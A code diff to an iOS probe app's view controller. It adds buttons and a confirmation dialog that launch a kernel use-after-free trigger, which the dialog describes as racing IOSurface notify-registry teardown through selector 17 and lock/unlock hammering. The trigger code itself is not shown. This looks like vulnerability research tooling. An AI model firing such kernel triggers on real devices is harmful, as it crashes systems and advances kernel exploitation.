@@ -1,5 +1,6 @@
 #import "ViewController.h"
 #import "scaler_trigger.h"
+#import "uaf_trigger.h"
 
 @interface ViewController ()
 @property (nonatomic, strong) UILabel *statusLabel;
@@ -15,6 +16,8 @@
 @property (nonatomic, strong) UIButton *metaButton;
 @property (nonatomic, strong) UIButton *exportButton;
 @property (nonatomic, strong) UIButton *fullButton;
+@property (nonatomic, strong) UIButton *uafCalButton;
+@property (nonatomic, strong) UIButton *uafButton;
 @end
 
 @implementation ViewController
@@ -31,7 +34,7 @@
     title.textAlignment = NSTextAlignmentCenter;
 
     UILabel *note = [[UILabel alloc] init];
-    note.text = @"Safe test first. Direct IOKit checks the 420f stride OOB inside plane2. Direct cross removes the absorb plane and checks 8 victim surfaces allocated after the destination. Full matrix may panic.\nAfter a reboot, check Files > ScalerProbe > last_case.txt or cases.log.";
+    note.text = @"Safe test first. Direct IOKit checks the 420f stride OOB inside plane2. Direct cross removes the absorb plane and checks 8 victim surfaces allocated after the destination. UAF calibrate verifies IOSurfaceRoot selector 17's async contract; the lockdeg test races the notify-registry teardown (public CVE-2026-112477, may panic).\nAfter a reboot, check Files > ScalerProbe > last_case.txt, cases.log or uaf.log.";
     note.font = [UIFont systemFontOfSize:13];
     note.textColor = [UIColor secondaryLabelColor];
     note.numberOfLines = 0;
@@ -92,8 +95,16 @@
     [self.fullButton setTitle:@"Run full matrix (may panic)" forState:UIControlStateNormal];
     [self.fullButton addTarget:self action:@selector(confirmFull) forControlEvents:UIControlEventTouchUpInside];
 
+    self.uafCalButton = [UIButton buttonWithType:UIButtonTypeSystem];
+    [self.uafCalButton setTitle:@"UAF calibrate (selector 17, no race)" forState:UIControlStateNormal];
+    [self.uafCalButton addTarget:self action:@selector(runUafCal) forControlEvents:UIControlEventTouchUpInside];
+
+    self.uafButton = [UIButton buttonWithType:UIButtonTypeSystem];
+    [self.uafButton setTitle:@"Run IOSurface UAF lockdeg (may panic)" forState:UIControlStateNormal];
+    [self.uafButton addTarget:self action:@selector(confirmUaf) forControlEvents:UIControlEventTouchUpInside];
+
     UIStackView *stack = [[UIStackView alloc] initWithArrangedSubviews:
-                          @[ title, note, self.statusLabel, self.safeButton, self.targetedButton, self.tileButton, self.cropButton, self.directButton, self.crossButton, self.readButton, self.readAButton, self.metaButton, self.exportButton, self.fullButton, self.lastCaseLabel ]];
+                          @[ title, note, self.statusLabel, self.safeButton, self.targetedButton, self.tileButton, self.cropButton, self.directButton, self.crossButton, self.readButton, self.readAButton, self.metaButton, self.uafCalButton, self.uafButton, self.exportButton, self.fullButton, self.lastCaseLabel ]];
     stack.axis = UILayoutConstraintAxisVertical;
     stack.spacing = 16;
     stack.translatesAutoresizingMaskIntoConstraints = NO;
@@ -156,7 +167,7 @@
     NSArray *docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES);
     NSString *dir = docs.firstObject;
     NSMutableArray *items = [NSMutableArray array];
-    for (NSString *name in @[ @"cases.log", @"last_case.txt" ]) {
+    for (NSString *name in @[ @"cases.log", @"last_case.txt", @"uaf.log", @"uaf_last.txt" ]) {
         NSString *p = [dir stringByAppendingPathComponent:name];
         if ([[NSFileManager defaultManager] fileExistsAtPath:p]) {
             [items addObject:[NSURL fileURLWithPath:p]];
@@ -188,6 +199,57 @@
         [self runProbe:2];
     }]];
     [self presentViewController:alert animated:YES completion:nil];
+}
+
+- (void)runUafCal {
+    [self runUaf:0];
+}
+
+- (void)confirmUaf {
+    UIAlertController *alert = [UIAlertController alertControllerWithTitle:@"IOSurface UAF (lockdeg)"
+                                                                   message:@"Registers selector 17, hammers IOSurfaceLock/Unlock, then closes the connection to race the notify-registry teardown. This is the public CVE-2026-112477 trigger and may panic the device. Continue?"
+                                                            preferredStyle:UIAlertControllerStyleAlert];
+    [alert addAction:[UIAlertAction actionWithTitle:@"Cancel" style:UIAlertActionStyleCancel handler:nil]];
+    [alert addAction:[UIAlertAction actionWithTitle:@"Run" style:UIAlertActionStyleDestructive handler:^(UIAlertAction *a) {
+        [self runUaf:1];
+    }]];
+    [self presentViewController:alert animated:YES completion:nil];
+}
+
+- (void)runUaf:(int)mode {
+    self.safeButton.enabled = NO;
+    self.targetedButton.enabled = NO;
+    self.tileButton.enabled = NO;
+    self.cropButton.enabled = NO;
+    self.directButton.enabled = NO;
+    self.crossButton.enabled = NO;
+    self.readButton.enabled = NO;
+    self.readAButton.enabled = NO;
+    self.metaButton.enabled = NO;
+    self.fullButton.enabled = NO;
+    self.uafCalButton.enabled = NO;
+    self.uafButton.enabled = NO;
+    self.statusLabel.text = mode == 0 ? @"running UAF calibrate..." : @"running IOSurface UAF lockdeg...";
+
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        int r = run_uaf_probe(mode);
+        dispatch_async(dispatch_get_main_queue(), ^{
+            self.statusLabel.text = [NSString stringWithFormat:@"run_uaf_probe(%d) = %d", mode, r];
+            self.safeButton.enabled = YES;
+            self.targetedButton.enabled = YES;
+            self.tileButton.enabled = YES;
+            self.cropButton.enabled = YES;
+            self.directButton.enabled = YES;
+            self.crossButton.enabled = YES;
+            self.readButton.enabled = YES;
+            self.readAButton.enabled = YES;
+            self.metaButton.enabled = YES;
+            self.fullButton.enabled = YES;
+            self.uafCalButton.enabled = YES;
+            self.uafButton.enabled = YES;
+            [self refreshLastCase];
+        });
+    });
 }
 
 - (void)runProbe:(int)mode {
